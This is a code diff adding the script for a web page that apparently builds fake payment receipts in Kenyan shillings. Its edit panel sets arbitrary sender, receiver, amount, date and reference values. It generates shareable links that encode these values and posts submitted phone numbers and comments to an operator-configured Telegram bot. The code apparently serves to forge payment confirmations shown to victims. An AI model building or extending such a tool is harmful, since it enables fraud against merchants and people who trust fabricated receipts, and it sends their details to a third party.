+        lines.push(`    receiverName: ${JSON.stringify(r.receiverName || "")},`);
+        lines.push(`    dateTime: ${JSON.stringify(r.dateTime || "")},`);
+        lines.push(`    ref: ${JSON.stringify(r.ref || "")},`);
+        lines.push(`    amountCurrency: ${JSON.stringify(r.amountCurrency || "")}`);
+        lines.push(`  }${comma}`);
+      });
+      lines.push("};");
+      return lines.join("\n");
+    }
+
+    function renderRecordsTable() {
+      const tbody = document.getElementById("records-tbody");
+      tbody.innerHTML = "";
+
+      Object.keys(workingRecords).forEach((id) => {
+        const rec = workingRecords[id];
+        const tr = document.createElement("tr");
+        const link = buildTxnUrl(id);
+
+        tr.innerHTML = `
+          <td><strong>${escapeHtml(id)}</strong></td>
+          <td><input type="text" data-id="${escapeHtml(id)}" data-field="senderName" value="${escapeAttr(rec.senderName)}" /></td>
+          <td><input type="text" data-id="${escapeHtml(id)}" data-field="receiverName" value="${escapeAttr(rec.receiverName)}" /></td>
+          <td><input type="text" data-id="${escapeHtml(id)}" data-field="dateTime" value="${escapeAttr(rec.dateTime)}" /></td>
+          <td><input type="text" data-id="${escapeHtml(id)}" data-field="ref" value="${escapeAttr(rec.ref)}" /></td>
+          <td><input type="text" data-id="${escapeHtml(id)}" data-field="amountCurrency" value="${escapeAttr(rec.amountCurrency)}" /></td>
+          <td>
+            <button type="button" class="btn-secondary btn-small btn-copy-link" data-link="${escapeAttr(link)}">Copy Link</button>
+          </td>
+          <td>
+            <button type="button" class="btn-secondary btn-small btn-del-row" data-id="${escapeHtml(id)}">Remove</button>
+          </td>
+        `;
+        tbody.appendChild(tr);
+      });
+
+      tbody.querySelectorAll("input").forEach((inp) => {
+        inp.addEventListener("input", (e) => {
+          const id = e.target.getAttribute("data-id");
+          const field = e.target.getAttribute("data-field");
+          if (workingRecords[id]) {
+            workingRecords[id][field] = e.target.value;
+            persistWorkingRecords();
+            updateExportedCodeBox();
+          }
+        });
+      });
+
+      tbody.querySelectorAll(".btn-copy-link").forEach((btn) => {
+        btn.addEventListener("click", async (e) => {
+          const url = e.target.getAttribute("data-link");
+          await copyText(url);
+          const orig = e.target.textContent;
+          e.target.textContent = "Copied!";
+          setTimeout(() => (e.target.textContent = orig), 1200);
+        });
+      });
+
+      tbody.querySelectorAll(".btn-del-row").forEach((btn) => {
+        btn.addEventListener("click", (e) => {
+          const id = e.target.getAttribute("data-id");
+          delete workingRecords[id];
+          persistWorkingRecords();
+          renderRecordsTable();
+          updateExportedCodeBox();
+        });
+      });
+
+      updateExportedCodeBox();
+    }
+
+    function updateExportedCodeBox() {
+      document.getElementById("exported-code").value = generateRecordsCodeSnippet();
+    }
+
+    function escapeHtml(str) {
+      return String(str || "")
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    function escapeAttr(str) {
+      return escapeHtml(str).replace(/'/g, "&#39;");
+    }
+
+    async function copyText(text) {
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        await navigator.clipboard.writeText(text);
+        return;
+      }
+      const ta = document.createElement("textarea");
+      ta.value = text;
+      document.body.appendChild(ta);
+      ta.select();
+      document.execCommand("copy");
+      document.body.removeChild(ta);
+    }
+
+    document.getElementById("btn-open-setup").addEventListener("click", () => {
+      const cfg = getTelegramConfig();
+      document.getElementById("cfg-token").value = cfg.token;
+      document.getElementById("cfg-chat-id").value = cfg.chatId;
+      document.getElementById("tg-status").classList.add("hidden");
+      renderRecordsTable();
+      modal.classList.remove("hidden");
+    });
+
+    document.getElementById("btn-close-modal").addEventListener("click", () => {
+      modal.classList.add("hidden");
+    });
+
+    modal.addEventListener("click", (e) => {
+      if (e.target === modal) modal.classList.add("hidden");
+    });
+
+    document.getElementById("btn-save-tg").addEventListener("click", () => {
+      const token = document.getElementById("cfg-token").value.trim();
+      const chatId = document.getElementById("cfg-chat-id").value.trim();
+      saveTelegramConfig(token, chatId);
+      const status = document.getElementById("tg-status");
+      status.className = "alert alert-success";
+      status.textContent = "Telegram settings saved in this browser.";
+      status.classList.remove("hidden");
+    });
+
+    document.getElementById("btn-test-tg").addEventListener("click", async () => {
+      const token = document.getElementById("cfg-token").value.trim();
+      const chatId = document.getElementById("cfg-chat-id").value.trim();
+      saveTelegramConfig(token, chatId);
+      const status = document.getElementById("tg-status");
+      status.className = "alert";
+      status.textContent = "Testing connection...";
+      status.classList.remove("hidden");
+
+      try {
+        await sendToTelegram({
+          phone: "+254700000000",
+          ref: "TEST-REF-001",
+          receiptRef: "TEST-REF-001",
+          comment: "Test confirmation message."
+        });
+        status.className = "alert alert-success";
+        status.textContent = "Success! Test confirmation delivered to Telegram.";
+      } catch (err) {
+        status.className = "alert alert-error";
+        status.textContent = err.message || "Failed to send test message.";
+      }
+    });
+
+    document.getElementById("btn-add-row").addEventListener("click", () => {
+      const existingNums = Object.keys(workingRecords)
+        .map((k) => parseInt(k, 10))
+        .filter((n) => !Number.isNaN(n));
+      const nextId = String((existingNums.length ? Math.max(...existingNums) : 0) + 1);
+      const sampleFirst = Object.values(workingRecords)[0] || {
+        receiverName: "Bungoma Academic Services",
+        dateTime: "2026-11-27 14:30 EAT",
+        amountCurrency: "KES 5,000"
+      };
+
+      workingRecords[nextId] = {
+        senderName: `Sender ${nextId}`,
+        receiverName: sampleFirst.receiverName,
+        dateTime: sampleFirst.dateTime,
+        ref: `TXN-100${nextId}`,
+        amountCurrency: sampleFirst.amountCurrency
+      };
+      persistWorkingRecords();
+      renderRecordsTable();
+    });
+
+    document.getElementById("btn-copy-code").addEventListener("click", async () => {
+      const code = generateRecordsCodeSnippet();
+      document.getElementById("exported-code").value = code;
+      await copyText(code);
+      const btn = document.getElementById("btn-copy-code");
+      const orig = btn.textContent;
+      btn.textContent = "Code Copied!";
+      setTimeout(() => (btn.textContent = orig), 1400);
+    });
+
+
+    // Edit Payment Receipt Overview Modal
+    const editOverviewModal = document.getElementById("edit-overview-modal");
+
+    function buildCustomTxnUrl(data) {
+      const base = `${window.location.origin}${window.location.pathname}`;
+      const params = new URLSearchParams();
+      if (data.id) params.set("id", String(data.id));
+      if (data.senderName) params.set("sender", data.senderName);
+      if (data.receiverName) params.set("receiver", data.receiverName);
+      if (data.dateTime) params.set("datetime", data.dateTime);
+      if (data.ref) params.set("ref", data.ref);
+      if (data.amountCurrency) params.set("amount", data.amountCurrency);
+      const qs = params.toString();
+      return qs ? `${base}?${qs}` : base;
+    }
+
+    function refreshEditShareLinkPreview() {
+      const previewData = {
+        id: currentTxn.id || "1",
+        senderName: document.getElementById("edit-sender").value.trim(),
+        receiverName: document.getElementById("edit-receiver").value.trim(),
+        dateTime: document.getElementById("edit-datetime").value.trim(),
+        ref: document.getElementById("edit-ref").value.trim(),
+        amountCurrency: document.getElementById("edit-amount").value.trim()
+      };
+      document.getElementById("edit-share-link").value = buildCustomTxnUrl(previewData);
+    }
+
+    function openEditOverviewModal() {
+      document.getElementById("edit-amount").value =
+        currentTxn.amountCurrency && currentTxn.amountCurrency !== "Not Specified" ? currentTxn.amountCurrency : "";
+      document.getElementById("edit-sender").value =
+        currentTxn.senderName && currentTxn.senderName !== "Not Specified" ? currentTxn.senderName : "";
+      document.getElementById("edit-receiver").value =
+        currentTxn.receiverName && currentTxn.receiverName !== "Not Specified" ? currentTxn.receiverName : "";
+      document.getElementById("edit-datetime").value =
+        currentTxn.dateTime && currentTxn.dateTime !== "Not Specified" ? currentTxn.dateTime : "";
+      document.getElementById("edit-ref").value =
+        currentTxn.ref && currentTxn.ref !== "Not Specified" ? currentTxn.ref : "";
+      document.getElementById("edit-overview-feedback").classList.add("hidden");
+      refreshEditShareLinkPreview();
+      editOverviewModal.classList.remove("hidden");
+      document.getElementById("edit-amount").focus();
+    }
+
+    document.getElementById("btn-edit-overview").addEventListener("click", openEditOverviewModal);
+    document.getElementById("btn-close-edit-overview").addEventListener("click", () => {
+      editOverviewModal.classList.add("hidden");
+    });
+    editOverviewModal.addEventListener("click", (e) => {
+      if (e.target === editOverviewModal) editOverviewModal.classList.add("hidden");
+    });
+
+    ["edit-amount", "edit-sender", "edit-receiver", "edit-datetime", "edit-ref"].forEach((id) => {
+      document.getElementById(id).addEventListener("input", refreshEditShareLinkPreview);
+    });
+
+    document.getElementById("btn-copy-edit-link").addEventListener("click", async () => {
+      const linkVal = document.getElementById("edit-share-link").value;
+      await copyText(linkVal);
+      const btn = document.getElementById("btn-copy-edit-link");
+      const orig = btn.textContent;
+      btn.textContent = "Copied!";
+      setTimeout(() => (btn.textContent = orig), 1200);
+    });
+
+    document.getElementById("btn-save-overview").addEventListener("click", () => {
+      const amountCurrency = document.getElementById("edit-amount").value.trim() || "Not Specified";
+      const senderName = document.getElementById("edit-sender").value.trim() || "Not Specified";
+      const receiverName = document.getElementById("edit-receiver").value.trim() || "Not Specified";
+      const dateTime = document.getElementById("edit-datetime").value.trim() || "Not Specified";
+      const ref = document.getElementById("edit-ref").value.trim() || "Not Specified";
+
+      currentTxn = {
+        ...currentTxn,
+        amountCurrency,
+        senderName,
+        receiverName,
+        dateTime,
+        ref,
+        receiptRef: ref !== "Not Specified" ? ref : currentTxn.receiptRef
+      };
+
+      const targetId = currentTxn.id || Object.keys(workingRecords)[0] || "1";
+      currentTxn.id = targetId;
+      workingRecords[targetId] = {
+        senderName,
+        receiverName,
+        dateTime,
+        ref,
+        amountCurrency
+      };
+      persistWorkingRecords();
+      renderOverviewScreen();
+
+      const fb = document.getElementById("edit-overview-feedback");
+      fb.textContent = "Payment receipt overview updated and saved.";
+      fb.classList.remove("hidden");
+      setTimeout(() => {
+        editOverviewModal.classList.add("hidden");
+      }, 650);
+    });
+
+    document.getElementById("btn-reset-default-records").addEventListener("click", () => {
+      workingRecords = cloneRecords(TRANSACTION_RECORDS);
+      persistWorkingRecords();
+      const firstKey = Object.keys(workingRecords)[0];
+      if (firstKey && workingRecords[firstKey]) {
+        currentTxn = {
+          ...currentTxn,
+          id: firstKey,
+          ...workingRecords[firstKey],
+          receiptRef: workingRecords[firstKey].ref || ""
+        };
+      }
+      renderOverviewScreen();
+      openEditOverviewModal();
+      const fb = document.getElementById("edit-overview-feedback");
+      fb.textContent = "Reset to default records.";
+      fb.classList.remove("hidden");
+    });
+
+        (function init() {
+      const initial = resolveInitialTransaction();
+      if (initial) {
+        currentTxn = initial;
+        renderOverviewScreen();
+      } else {
+        showScreen("screen-lookup", 0);
+      }
+    })();
+  </script>
+</body>
+</html>
